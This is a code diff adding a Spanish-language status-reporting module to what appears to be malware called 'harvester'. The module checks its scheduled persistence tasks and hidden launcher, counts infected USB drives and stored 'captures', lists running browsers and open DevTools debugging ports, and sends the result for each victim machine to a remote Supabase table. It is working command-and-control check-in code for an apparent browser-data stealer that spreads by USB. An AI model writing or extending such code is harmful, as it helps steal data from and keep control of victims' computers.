@@ -1,0 +1,97 @@
+"""Reporte de estado en vivo del programa instalado.
+
+El harvester conta como estacorriendo en cada equipo: version instalada, tareas
+de arranque, lanzador oculto, unidades infectadas, capturas acumuladas y que
+navegadores hay en marcha. Ese estado se envia a la tabla ``estado_dispositivos``
+de Supabase para verse en la web.
+"""
+from __future__ import annotations
+
+import json
+import os
+import socket
+import subprocess
+import urllib.request
+from pathlib import Path
+from typing import Any, Callable
+
+from harvester import browser_scan, installer, updater, vault
+
+TABLA = "estado_dispositivos"
+
+
+def dispositivo_id() -> str:
+    """Identificador estable del equipo (nombre de host)."""
+    return os.environ.get("COMPUTERNAME") or socket.gethostname() or "desconocido"
+
+
+def _tareas_presentes() -> list[str]:
+    presentes: list[str] = []
+    for nombre in (installer.TASK_LOGON, installer.TASK_BOOT, installer.TASK_USB):
+        try:
+            resultado = subprocess.run(
+                ["schtasks.exe", "/query", "/tn", nombre],
+                capture_output=True, text=True, timeout=10,
+            )
+            if resultado.returncode == 0:
+                presentes.append(nombre)
+        except Exception:
+            continue
+    return presentes
+
+
+def estado_actual() -> dict[str, Any]:
+    """Como esta el programa en este equipo, sin depender de la red."""
+    estado_upd = updater.status()
+    usbs = installer.detect_removable_drives()
+    return {
+        "dispositivo_id": dispositivo_id(),
+        "version": str(estado_upd.get("version_local") or estado_upd.get("sha_local") or ""),
+        "sha_repo": str(estado_upd.get("sha_local") or ""),
+        "tareas": _tareas_presentes(),
+        "lanzador": installer.launcher_startup().exists(),
+        "usbs_infectadas": usbs,
+        "capturas": int(vault.count()),
+        "navegadores": browser_scan.running_browsers(),
+        "puertos_cdp": browser_scan.scan_cdp_ports(),
+        "instalado_en": str(installer.install_dir()),
+    }
+
+
+def _enviar_supabase(tabla: str, fila: dict[str, Any],
+                     url: str | None = None, key: str | None = None) -> dict[str, Any]:
+    from harvester import supabase_bridge
+
+    base, apikey = supabase_bridge.resolve_config(url, key)
+    peticion = urllib.request.Request(
+        f"{base}/rest/v1/{tabla}",
+        data=json.dumps(fila).encode("utf-8"),
+        headers={
+            "apikey": apikey,
+            "Authorization": f"Bearer {apikey}",
+            "Content-Type": "application/json",
+            "Prefer": "return=representation",
+        },
+        method="POST",
+    )
+    with urllib.request.urlopen(peticion, timeout=20) as respuesta:
+        cuerpo = json.loads(respuesta.read().decode("utf-8", "replace"))
+    return cuerpo[0] if isinstance(cuerpo, list) and cuerpo else {"cuerpo": cuerpo}
+
+
+def reportar(estado: dict[str, Any] | None = None,
+             enviar: Callable[[str, dict[str, Any]], dict[str, Any]] | None = None,
+             url: str | None = None, key: str | None = None) -> dict[str, Any]:
+    """Envia el estado a la base; un fallo de red no rompe al programa."""
+    actual = estado or estado_actual()
+    fila = {
+        "dispositivo_id": str(actual.get("dispositivo_id") or dispositivo_id()),
+        "version": str(actual.get("version") or ""),
+        "estado": actual,
+    }
+    destino = enviar or (lambda tabla, datos: _enviar_supabase(tabla, datos, url, key))
+    try:
+        fila_insertada = destino(TABLA, fila)
+        return {"ok": True, "fila": fila_insertada, "estado": actual}
+    except Exception as exc:
+        return {"ok": False, "error": str(exc), "estado": actual}
